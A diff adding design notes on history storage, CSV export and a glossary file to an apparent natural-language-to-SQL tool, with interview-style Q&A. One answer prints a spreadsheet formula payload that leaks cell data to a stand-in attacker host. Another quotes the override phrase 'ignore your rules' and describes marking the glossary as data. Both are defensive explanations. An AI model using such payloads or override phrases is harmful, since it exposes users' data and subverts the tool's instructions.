@@ -343,3 +343,63 @@ It also makes the separation clear: the server sends a checked recipe, the brows
 **Q: What if the chart can't be drawn?**
 The table is always shown first, so the answer is never lost. A spec that fails the check falls back to the table
 with a reason; a drawing error in the browser is shown in place of the chart.
+
+## Phase 5: history, CSV export, glossary
+
+### What was built
+
+- **History**: `HistoryStore` saves each question in an H2 database file (`data/history.mv.db`, set by
+  `QM_HISTORY_DIR`). `HistoryRecorder` sits between the question service and the browser: it passes every event
+  on and saves one entry when the question ends (answered, needs a clarification, or failed).
+  `GET /api/history` returns the last 50. The UI lists them with an "Ask again" button. Result rows are never
+  saved, only the question, clarifications, SQL, assumptions, row count and outcome.
+- **CSV export**: made in the browser from the rows on screen (`csv.js`). Text cells that start with
+  `= + - @`, a tab or a carriage return get a `'` in front, so a spreadsheet won't run them as formulas.
+- **Glossary**: an optional text file (`QM_GLOSSARY_FILE`, default `glossary.txt`) with lines like
+  `revenue: ...`. It's read once at startup with limits (100 terms, 500 characters each, 20 KB file) and sent
+  to the SQL Writer and Verifier in a `<glossary>` block. Terms used in the question also help pick tables.
+  `GET /api/glossary` shows the terms in the UI.
+
+### Data flow
+
+1. Startup: the glossary file is read and checked. A mistake stops startup with the line number.
+2. A question comes in. If it says "revenue", the definition's words (orders, quantity...) help choose tables.
+3. The writer and verifier see `<glossary>` next to `<schema>`, both marked as data, not instructions.
+4. When the answer (or failure, or clarifying question) is sent, the recorder writes one row to H2.
+5. The browser reloads `/api/history`. "Ask again" sends the saved question and clarifications again.
+6. "Download CSV" turns the rows already in the browser into a file. Nothing goes to the server.
+
+### Interview Q&A
+
+**Q: Why H2 for history and not the user's MySQL?**
+Our MySQL user is read-only on purpose, and we refuse to start if it can write. History needs writes, so it
+lives in a separate, local, embedded database: no server to install, one file, easy to delete. It's also not a
+Spring `DataSource` bean, so no other code can accidentally use it instead of MySQL.
+
+**Q: Why not save the result rows in history?**
+Privacy and freshness. The rows are the user's business data; keeping copies in another file is a new place
+for them to leak. And data changes, so "Ask again" should run the query again rather than show old numbers.
+
+**Q: What is CSV formula injection?**
+Spreadsheet apps run a cell that starts with `=`, `+`, `-` or `@` as a formula. If a customer's name in the
+database is `=HYPERLINK("http://evil.example?"&A1, "Click")`, opening the exported CSV could send data to an
+attacker or worse. We prefix such text cells with `'` (the OWASP recommendation), which shows them as plain
+text. Real numbers like `-5` are left alone because they are numbers, not text.
+
+**Q: Why build the CSV in the browser?**
+The browser already has the rows. A server endpoint would have to run the query again or keep the rows in
+memory. Building it in the browser is simpler and the data doesn't travel again.
+
+**Q: Could someone use the glossary for prompt injection?**
+They could write "ignore your rules" in it, but it doesn't matter for safety: the glossary is put in a
+`<glossary>` block that the system prompt calls data, tags inside it are removed, and above all, every safety
+rule is enforced in Java (validator, read-only user, timeouts). The worst a bad glossary can do is make
+answers wrong, which is why the user owns and controls the file.
+
+**Q: Why does the whole glossary go to the model, but not the whole schema?**
+The glossary is small by design (at most 100 short terms), and a term in the definition of another term may
+matter. A big schema can be thousands of columns, so there we pick the relevant tables.
+
+**Q: What happens if saving history fails?**
+The recorder catches and logs the error. The user still gets the answer: history is a convenience, not part of
+answering.
